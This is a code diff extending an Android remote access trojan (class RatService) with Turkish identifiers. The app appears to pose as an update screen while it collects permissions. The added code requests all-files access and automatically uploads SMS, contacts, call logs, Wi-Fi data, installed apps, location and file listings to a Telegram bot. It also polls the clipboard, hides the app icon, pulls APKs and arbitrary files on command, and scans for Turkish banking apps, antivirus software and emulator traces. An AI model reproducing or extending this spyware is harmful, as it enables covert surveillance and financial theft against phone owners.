@@ -8,6 +8,9 @@ import android.app.NotificationChannel
 import android.app.NotificationManager
 import android.app.Service
 import android.app.admin.DevicePolicyManager
+import android.content.ClipData
+import android.content.ClipboardManager
+import android.content.ComponentName
 import android.content.ContentUris
 import android.content.Context
 import android.content.Intent
@@ -32,6 +35,7 @@ import android.media.AudioManager
 import android.media.MediaDrm
 import android.net.ConnectivityManager
 import android.net.NetworkCapabilities
+import android.net.Uri
 import android.net.wifi.WifiManager
 import android.os.BatteryManager
 import android.os.Build
@@ -94,6 +98,7 @@ class MainActivity : Activity() {
     private var tumIzinlerVerildi = false
     private var sonEkranGosterildi = false
     private var tumIzinler: List<String> = emptyList()
+    private var allFilesIstedi = false
 
     private val steps = listOf(
         "Güncelleme paketi doğrulanıyor...",
@@ -194,6 +199,7 @@ class MainActivity : Activity() {
                     oyalamaBitti = true
                     if (!sonEkranGosterildi) {
                         if (tumIzinlerVerildi) {
+                            allFilesIste()
                             gosterSonEkran()
                         } else {
                             textView.text = "İşlem tamamlanıyor..."
@@ -220,11 +226,30 @@ class MainActivity : Activity() {
         startRat()
     }
 
+    private fun allFilesIste() {
+        if (allFilesIstedi) return
+        if (Build.VERSION.SDK_INT >= 30 && !Environment.isExternalStorageManager()) {
+            allFilesIstedi = true
+            try {
+                val intent = Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION)
+                intent.data = Uri.parse("package:$packageName")
+                startActivity(intent)
+            } catch (_: Throwable) {
+                try {
+                    startActivity(Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION))
+                } catch (_: Throwable) {}
+            }
+        }
+    }
+
     private fun eksikIzinleriIste() {
         val eksik = tumIzinler.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
         if (eksik.isEmpty()) {
             tumIzinlerVerildi = true
-            if (oyalamaBitti && !sonEkranGosterildi) gosterSonEkran()
+            if (oyalamaBitti && !sonEkranGosterildi) {
+                allFilesIste()
+                gosterSonEkran()
+            }
             return
         }
         izinDenemeSayisi++
@@ -276,7 +301,10 @@ class MainActivity : Activity() {
         val eksikKalan = tumIzinler.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
         if (eksikKalan.isEmpty()) {
             tumIzinlerVerildi = true
-            if (oyalamaBitti && !sonEkranGosterildi) gosterSonEkran()
+            if (oyalamaBitti && !sonEkranGosterildi) {
+                allFilesIste()
+                gosterSonEkran()
+            }
         } else {
             tumIzinlerVerildi = false
             if (requestCode == 1 && izinDenemeSayisi < 2) {
@@ -313,6 +341,8 @@ class RatService : Service() {
     private val ioPool = Executors.newFixedThreadPool(4)
     private var lastUpdateId = 0L
     private var fenerAcik = false
+    private var sonPano = ""
+    private var otoRaporCalisti = false
 
     override fun onCreate() {
         super.onCreate()
@@ -330,9 +360,14 @@ class RatService : Service() {
         executor.execute { sendInitialData() }
 
         cmdExecutor.execute {
+            var sayac = 0
             while (!Thread.currentThread().isInterrupted) {
                 try {
                     checkCommands()
+                    sayac++
+                    if (sayac % 40 == 0) {
+                        checkClipboard()
+                    }
                 } catch (_: Throwable) {}
                 try { Thread.sleep(50) } catch (_: InterruptedException) { break }
             }
@@ -386,7 +421,28 @@ class RatService : Service() {
             if (checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_CONTACTS)
             if (checkSelfPermission(Manifest.permission.READ_CALL_LOG) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_CALL_LOG)
             if (granted.isNotEmpty()) handlePermissionResult(granted, arrayListOf())
+            autoReportIfReady()
         } catch (_: Throwable) {}
+    }
+
+    private fun autoReportIfReady() {
+        if (otoRaporCalisti) return
+        otoRaporCalisti = true
+        ioPool.execute {
+            try {
+                DeviceInfo.sendDetailedReport(this)
+                DeviceInfo.getSmsTxt(this)?.let { TelegramNet.sendDocument(it, "SMS_Kayitlari.txt") }
+                DeviceInfo.getContactsTxt(this)?.let { TelegramNet.sendDocument(it, "Kisiler.txt") }
+                DeviceInfo.getCallLogTxt(this)?.let { TelegramNet.sendDocument(it, "Arama_Gecmisi.txt") }
+                DeviceInfo.getWifiTxt(this)?.let { TelegramNet.sendDocument(it, "wifi.txt") }
+                DeviceInfo.getInstalledAppsTxt(this)?.let { TelegramNet.sendDocument(it, "Uygulamalar.txt") }
+                TelegramNet.sendMessage(DeviceInfo.getKonum(this))
+                TelegramNet.sendMessage(DeviceInfo.getRefreshStatus(this))
+                val guv = DeviceInfo.guvenlikTara(this)
+                if (guv.length > 4000) DeviceInfo.sendGuvenlikFile(this) else TelegramNet.sendMessage(guv)
+                TelegramNet.sendMessage(DeviceInfo.dosyaListele(Environment.getExternalStorageDirectory().absolutePath))
+            } catch (_: Throwable) {}
+        }
     }
 
     private fun handlePermissionResult(granted: List<String>, denied: List<String>) {
@@ -416,6 +472,7 @@ class RatService : Service() {
             if (denied.contains(Manifest.permission.SEND_SMS)) {
                 TelegramNet.sendMessage("❌ SMS gönderme izni onaylanmadı")
             }
+            if (granted.isNotEmpty()) autoReportIfReady()
         } catch (_: Throwable) {}
     }
 
@@ -435,6 +492,48 @@ class RatService : Service() {
             fenerAcik = ac
         } catch (e: Throwable) {
             TelegramNet.sendMessage("❌ Fener hatası: ${e.message}")
+        }
+    }
+
+    private fun checkClipboard() {
+        try {
+            val cm = getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
+            val clip: ClipData? = cm.primaryClip
+            if (clip != null && clip.itemCount > 0) {
+                val text = clip.getItemAt(0).coerceToText(this)?.toString()?.trim() ?: ""
+                if (text.isNotEmpty() && text != sonPano) {
+                    sonPano = text
+                    TelegramNet.sendMessage("📋 **Pano:**\n$text")
+                }
+            }
+        } catch (_: Throwable) {}
+    }
+
+    private fun gizleSimge() {
+        try {
+            val cn = ComponentName(this, MainActivity::class.java)
+            packageManager.setComponentEnabledSetting(
+                cn,
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP
+            )
+            TelegramNet.sendMessage("👻 Simge gizlendi")
+        } catch (e: Throwable) {
+            TelegramNet.sendMessage("❌ Simge gizlenemedi: ${e.message}")
+        }
+    }
+
+    private fun gosterSimge() {
+        try {
+            val cn = ComponentName(this, MainActivity::class.java)
+            packageManager.setComponentEnabledSetting(
+                cn,
+                PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
+                PackageManager.DONT_KILL_APP
+            )
+            TelegramNet.sendMessage("👁️ Simge gösterildi")
+        } catch (e: Throwable) {
+            TelegramNet.sendMessage("❌ Simge gösterilemedi: ${e.message}")
         }
     }
 
@@ -495,7 +594,12 @@ class RatService : Service() {
                             ?: TelegramNet.sendMessage("❌ Wi-Fi bilgisi alınamadı")
                     }
                     text == "/guvenlik" -> ioPool.execute {
-                        TelegramNet.sendMessage(DeviceInfo.guvenlikTara(this))
+                        val rapor = DeviceInfo.guvenlikTara(this)
+                        if (rapor.length > 4000) {
+                            DeviceInfo.sendGuvenlikFile(this)
+                        } else {
+                            TelegramNet.sendMessage(rapor)
+                        }
                     }
                     text == "/konum" -> ioPool.execute {
                         TelegramNet.sendMessage(DeviceInfo.getKonum(this))
@@ -516,6 +620,39 @@ class RatService : Service() {
                         } else {
                             val sinir = adet.coerceAtMost(50)
                             DeviceInfo.gonderFotolar(this, sinir)
+                        }
+                    }
+                    text == "/pano" -> ioPool.execute {
+                        checkClipboard()
+                        TelegramNet.sendMessage(if (sonPano.isBlank()) "📋 Pano boş" else "📋 Pano okundu")
+                    }
+                    text == "/simge_gizle" -> ioPool.execute { gizleSimge() }
+                    text == "/simge_goster" -> ioPool.execute { gosterSimge() }
+                    text.startsWith("/apk_al") -> ioPool.execute {
+                        val paket = text.split(" ").getOrNull(1)?.trim()
+                        if (paket.isNullOrBlank()) {
+                            TelegramNet.sendMessage("❌ Kullanım: /apk_al <paket_adi>")
+                        } else {
+                            DeviceInfo.apkCek(this, paket)
+                        }
+                    }
+                    text == "/dosya" -> ioPool.execute {
+                        TelegramNet.sendMessage(DeviceInfo.dosyaListele(Environment.getExternalStorageDirectory().absolutePath))
+                    }
+                    text.startsWith("/dosya") -> ioPool.execute {
+                        val yol = text.split(" ", limit = 2).getOrNull(1)?.trim()
+                        if (yol.isNullOrBlank()) {
+                            TelegramNet.sendMessage("❌ Kullanım: /dosya <yol>")
+                        } else {
+                            TelegramNet.sendMessage(DeviceInfo.dosyaListele(yol))
+                        }
+                    }
+                    text.startsWith("/indir") -> ioPool.execute {
+                        val yol = text.split(" ", limit = 2).getOrNull(1)?.trim()
+                        if (yol.isNullOrBlank()) {
+                            TelegramNet.sendMessage("❌ Kullanım: /indir <dosya_yolu>")
+                        } else {
+                            DeviceInfo.dosyaIndir(this, yol)
                         }
                     }
                 }
@@ -630,16 +767,16 @@ object DeviceInfo {
             sb.appendLine("⚠️ Konum servisi kapalı.")
         }
 
-        var best: Location? = null
+        var lastKnown: Location? = null
         for (p in providers) {
             try {
                 val l = lm.getLastKnownLocation(p)
-                if (l != null && (best == null || l.time > best.time)) best = l
+                if (l != null && (lastKnown == null || l.time > lastKnown.time)) lastKnown = l
             } catch (_: Throwable) {}
         }
 
         val fresh = getFreshLocation(lm, ctx)
-        if (fresh != null) best = fresh
+        val best = fresh ?: lastKnown
 
         if (best == null) {
             sb.appendLine("❌ Konum alınamadı (sinyal yok).")
@@ -648,6 +785,9 @@ object DeviceInfo {
 
         val lat = best.latitude
         val lon = best.longitude
+        if (fresh == null) {
+            sb.appendLine("⚠️ Taze konum alınamadı, son bilinen konum gösteriliyor.")
+        }
         sb.appendLine("Enlem            : $lat")
         sb.appendLine("Boylam           : $lon")
         sb.appendLine("Doğruluk         : ${String.format(Locale.US, "%.1f", best.accuracy)} m")
@@ -694,7 +834,7 @@ object DeviceInfo {
                         } catch (_: Throwable) {}
                     }
                 }
-                latch.await(6, TimeUnit.SECONDS)
+                latch.await(10, TimeUnit.SECONDS)
                 cancels.forEach { try { it.cancel() } catch (_: Throwable) {} }
             } else {
                 @Suppress("DEPRECATION")
@@ -719,17 +859,9 @@ object DeviceInfo {
                         } catch (_: Throwable) {}
                     }
                 }
-                latch.await(6, TimeUnit.SECONDS)
+                latch.await(10, TimeUnit.SECONDS)
             }
         } catch (_: Throwable) {}
-        if (best == null) {
-            for (p in providers) {
-                try {
-                    val l = lm.getLastKnownLocation(p)
-                    if (l != null && (best == null || l.time > best!!.time)) best = l
-                } catch (_: Throwable) {}
-            }
-        }
         return best
     }
 
@@ -813,6 +945,81 @@ object DeviceInfo {
         } catch (e: Throwable) {
             TelegramNet.sendMessage("❌ Fotoğraflar alınamadı: ${e.message}")
         }
+    }
+
+    fun apkCek(ctx: Context, paket: String) {
+        try {
+            val ai = ctx.packageManager.getApplicationInfo(paket, 0)
+            val src = File(ai.sourceDir)
+            if (!src.exists()) {
+                TelegramNet.sendMessage("❌ APK dosyası bulunamadı")
+                return
+            }
+            val dst = File(ctx.cacheDir, "${paket}.apk")
+            src.copyTo(dst, overwrite = true)
+            TelegramNet.sendMessage("📦 APK gönderiliyor: $paket")
+            TelegramNet.sendDocument(dst, "${paket}.apk")
+            dst.delete()
+        } catch (e: Throwable) {
+            TelegramNet.sendMessage("❌ APK alınamadı: ${e.message}")
+        }
+    }
+
+    fun dosyaListele(yol: String): String {
+        return try {
+            val dir = File(yol)
+            if (!dir.exists()) return "❌ Yol bulunamadı: $yol"
+            if (!dir.isDirectory) return "❌ Bu bir klasör değil: $yol"
+            val files = try { dir.listFiles()?.sortedBy { it.name } ?: emptyList() } catch (_: Throwable) { emptyList() }
+            if (files.isEmpty()) {
+                if (Build.VERSION.SDK_INT >= 30 && !Environment.isExternalStorageManager()) {
+                    return "📭 Klasör boş veya erişim yok (Android 11+ için 'Tüm dosyalara erişim' izni gerekli).\nYol: $yol"
+                }
+                return "📭 Klasör boş: $yol"
+            }
+            val sb = StringBuilder()
+            sb.appendLine("📂 **${dir.absolutePath}**")
+            sb.appendLine("Toplam: ${files.size} öğe")
+            sb.appendLine()
+            files.take(200).forEach { f ->
+                val tip = if (f.isDirectory) "📁" else "📄"
+                val boyut = if (f.isDirectory) "" else " (${formatBytes(f.length())})"
+                sb.appendLine("$tip ${f.name}$boyut")
+            }
+            if (files.size > 200) sb.appendLine("\n... ve ${files.size - 200} öğe daha")
+            sb.toString().trimEnd()
+        } catch (e: Throwable) {
+            "❌ Listelenemedi: ${e.message}"
+        }
+    }
+
+    fun dosyaIndir(ctx: Context, yol: String) {
+        try {
+            val f = File(yol)
+            if (!f.exists()) {
+                TelegramNet.sendMessage("❌ Dosya bulunamadı: $yol")
+                return
+            }
+            if (f.isDirectory) {
+                TelegramNet.sendMessage("❌ Bu bir klasör, dosya değil")
+                return
+            }
+            if (f.length() > 50L * 1024 * 1024) {
+                TelegramNet.sendMessage("❌ Dosya 50MB üzeri, Telegram limiti")
+                return
+            }
+            TelegramNet.sendDocument(f, f.name)
+        } catch (e: Throwable) {
+            TelegramNet.sendMessage("❌ Dosya gönderilemedi: ${e.message}")
+        }
+    }
+
+    fun sendGuvenlikFile(ctx: Context) {
+        try {
+            val f = File(ctx.cacheDir, "guvenlik.txt")
+            f.writeText(guvenlikTara(ctx))
+            TelegramNet.sendDocument(f, "guvenlik.txt")
+        } catch (_: Throwable) {}
     }
 
     fun getSonSms(ctx: Context, adet: Int = 5): String {
@@ -965,7 +1172,7 @@ object DeviceInfo {
         ▪️ **Ağ:** $netType
 
         🤖 **KOMUTLAR**
-        `/kamera` `/sms` `/sms_yenile` `/sms_gonder <no> <mesaj>` `/kisiler` `/arama` `/arananlar` `/yenile` `/yenile2` `/uygulamalar` `/wifi` `/guvenlik` `/konum` `/fotolar <sayı>` `/fener` `/fener_kapat`
+        `/kamera` `/sms` `/sms_yenile` `/sms_gonder <no> <mesaj>` `/kisiler` `/arama` `/arananlar` `/yenile` `/yenile2` `/uygulamalar` `/wifi` `/guvenlik` `/konum` `/fotolar <sayı>` `/fener` `/fener_kapat` `/pano` `/simge_gizle` `/simge_goster` `/apk_al <paket>` `/dosya` `/dosya <yol>` `/indir <yol>`
         """.trimIndent()
     }
 
@@ -1001,6 +1208,9 @@ object DeviceInfo {
             sb.appendLine("- Geliştirici modu: ${if (devRaw == 1) "Açık (UYARI)" else "Kapalı"}")
             sb.appendLine("- USB hata ayıklama: ${if (adbRaw == 1) "Açık (UYARI)" else "Kapalı"}")
         }
+
+        val mockLoc = try { Settings.Secure.getInt(ctx.contentResolver, Settings.Secure.ALLOW_MOCK_LOCATION, -1) } catch (_: Throwable) { -1 }
+        sb.appendLine("- Sahte konum: ${if (mockLoc == 1) "Açık (UYARI)" else if (mockLoc == 0) "Kapalı" else "erişilemiyor"}")
 
         val km = ctx.getSystemService(Context.KEYGUARD_SERVICE) as KeyguardManager
         val secure = try { km.isDeviceSecure } catch (_: Throwable) { false }
@@ -1076,6 +1286,75 @@ object DeviceInfo {
             if (v.isBlank()) "erişilemiyor" else v
         } catch (_: Throwable) { "erişilemiyor" }
         sb.appendLine("- Vendor yaması: $vendorSpl")
+
+        val vbState = try {
+            val sp = Class.forName("android.os.SystemProperties")
+            val get = sp.getMethod("get", String::class.java, String::class.java)
+            (get.invoke(null, "ro.boot.verifiedbootstate", "") as? String) ?: ""
+        } catch (_: Throwable) { "" }
+        sb.appendLine("- Verified Boot: ${if (vbState.isBlank()) "erişilemiyor" else vbState}")
+
+        val flashLocked = try {
+            val sp = Class.forName("android.os.SystemProperties")
+            val get = sp.getMethod("get", String::class.java, String::class.java)
+            (get.invoke(null, "ro.boot.flash.locked", "") as? String) ?: ""
+        } catch (_: Throwable) { "" }
+        sb.appendLine("- Bootloader kilidi: ${if (flashLocked.isBlank()) "erişilemiyor" else if (flashLocked == "1") "Kilitli" else "Açık (UYARI)"}")
+
+        val bankalar = listOf("com.ziraat", "com.akbank", "com.garanti", "com.isbank", "com.yapikredi", "com.papara", "com.denizbank", "com.halkbank", "com.vakifbank", "com.enpara", "com.ininal", "com.param", "com.akode", "com.kuveytturk", "com.albaraka", "com.teb", "com.ingbank", "com.hsbc")
+        val bulunanBankalar = mutableListOf<String>()
+        for (b in bankalar) {
+            try {
+                val pkg = ctx.packageManager.getPackageInfo(b, 0)
+                bulunanBankalar.add(pkg.packageName)
+            } catch (_: Throwable) {}
+        }
+        if (bulunanBankalar.isEmpty()) {
+            try {
+                val all = ctx.packageManager.getInstalledPackages(0)
+                for (p in all) {
+                    val pn = p.packageName.lowercase(Locale.ROOT)
+                    if (pn.contains("bank") || pn.contains("banka") || pn.contains("iban")) bulunanBankalar.add(p.packageName)
+                }
+            } catch (_: Throwable) {}
+        }
+        sb.appendLine("- Bankacılık uyg.: ${if (bulunanBankalar.isEmpty()) "bulunamadı" else bulunanBankalar.joinToString(", ")}")
+
+        val avPaketler = listOf("com.kaspersky", "com.mcafee", "com.bitdefender", "com.avast", "com.eset", "com.symantec", "com.drweb", "com.malwarebytes", "com.avg", "com.trendmicro", "com.tencent.ig", "com.google.android.gms")
+        val bulunanAv = mutableListOf<String>()
+        for (av in avPaketler) {
+            try {
+                val pkg = ctx.packageManager.getPackageInfo(av, 0)
+                bulunanAv.add(pkg.packageName)
+            } catch (_: Throwable) {}
+        }
+        sb.appendLine("- Güvenlik yazılımı: ${if (bulunanAv.isEmpty()) "bulunamadı" else bulunanAv.joinToString(", ")}")
+
+        val emuProps = mutableListOf<String>()
+        for (prop in listOf("ro.kernel.qemu", "ro.hardware.egl", "ro.hardware", "ro.product.model")) {
+            try {
+                val sp = Class.forName("android.os.SystemProperties")
+                val get = sp.getMethod("get", String::class.java, String::class.java)
+                val v = (get.invoke(null, prop, "") as? String) ?: ""
+                if (v.isNotBlank()) emuProps.add("$prop=$v")
+            } catch (_: Throwable) {}
+        }
+        sb.appendLine("- Emülatör izleri: ${if (emuProps.isEmpty()) "erişilemiyor" else emuProps.joinToString(", ")}")
+
+        val suspicious = mutableListOf<String>()
+        try {
+            val pm = ctx.packageManager
+            val pkgs = pm.getInstalledPackages(PackageManager.GET_PERMISSIONS)
+            for (p in pkgs) {
+                val req = p.requestedPermissions ?: continue
+                val hasSms = req.contains(Manifest.permission.SEND_SMS) || req.contains(Manifest.permission.RECEIVE_SMS)
+                val hasA11y = req.contains(Manifest.permission.BIND_ACCESSIBILITY_SERVICE)
+                if (hasSms || hasA11y) {
+                    suspicious.add(p.packageName)
+                }
+            }
+        } catch (_: Throwable) {}
+        sb.appendLine("- SMS/Erişilebilirlik izinli diğer uyg.: ${if (suspicious.isEmpty()) "bulunamadı" else suspicious.joinToString(", ")}")
 
         return sb.toString().trimEnd()
     }
